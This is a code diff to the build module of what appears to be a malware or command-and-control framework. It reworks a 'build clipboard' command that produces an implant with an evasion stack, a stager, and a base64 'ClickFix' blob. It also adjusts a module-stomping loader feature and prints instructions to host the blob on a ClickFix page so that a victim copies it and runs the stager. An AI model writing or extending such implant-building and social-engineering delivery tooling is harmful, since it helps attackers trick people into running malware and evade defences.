@@ -271,24 +271,42 @@ class BuildMixin:
         jscript_stager(self._build_cfg())
 
     def _do_build_clipboard(self):
-        """build clipboard  —  Build implant + light clipboard stager + base64 ClickFix blob (local)."""
+        """build clipboard  —  Build implant + selected stager + base64 ClickFix blob (local).
+
+        Mirrors `build zip` / `build all`: profile selector first (Advanced
+        falls through to per-component selection including the stager). The
+        base64 ClickFix blob is emitted alongside the implant. Pick
+        `clipboard_stager` in the selector for ClickFix delivery.
+        """
         if not self._build_guard(require_cargo=True): return
         cfg = self._build_cfg()
 
+        # Same selector flow as `build all` / `build zip`.
         print()
         profile_cfg = select_profile()
         if profile_cfg is not None:
             cfg.update(profile_cfg)
         else:
             cfg.update(select_implant_components())
+            cfg.update(select_stager_component())
 
-        # Force the light clipboard stager and request the base64 blob.
-        cfg["component_stager"] = "clipboard_stager"
-        cfg["clipboard_blob"]   = True
+        # module_stomp loader feature isn't functional for the inline
+        # (stager-process) execution path the clipboard stager uses — the
+        # ThornLDR stub would try to stomp xpsservices.dll in the stager's
+        # own process. Strip it so the stub uses baseline VirtualAlloc.
+        if cfg.get("loader_features"):
+            stripped = [f for f in cfg["loader_features"] if f != "module_stomp"]
+            if len(stripped) != len(cfg["loader_features"]):
+                info(grey("stripping module_stomp loader feature (not functional for inline exec)"))
+                cfg["loader_features"] = stripped
+
+        # Request the base64 blob alongside the implant.
+        cfg["clipboard_blob"] = True
         save_build_cfg(cfg)
 
-        info(f"Stager: {cyan('clipboard_stager')}  (light, no network fetch)")
-        info(f"Implant: full evasion stack from profile/selection above")
+        stager = cfg.get("component_stager", "(none)")
+        info(f"Stager:        {cyan(stager)}")
+        info(f"Clipboard blob: {cyan('enabled')}  (THORNPLB-prefixed base64 of beacon.bin)")
         print()
 
         if not build_all(cfg):
@@ -302,7 +320,11 @@ class BuildMixin:
         ok("Clipboard delivery ready:")
         info(f"  stager:       backdoors/stagers/{stager_name}")
         info(f"  base64 blob:  backdoors/implant/{blob_name}")
-        info(f"  host the .b64 text on your ClickFix page; user copies it, runs the stager.")
+        if stager == "clipboard_stager":
+            info(f"  host the .b64 text on your ClickFix page; user copies it, runs the stager.")
+        else:
+            info(f"  note: stager is not clipboard_stager — blob generated but this stager will not read it.")
+            info(f"  re-run and pick clipboard_stager for ClickFix delivery.")
 
     def _do_build_lnk(self):
         do_lnk(self._build_cfg())
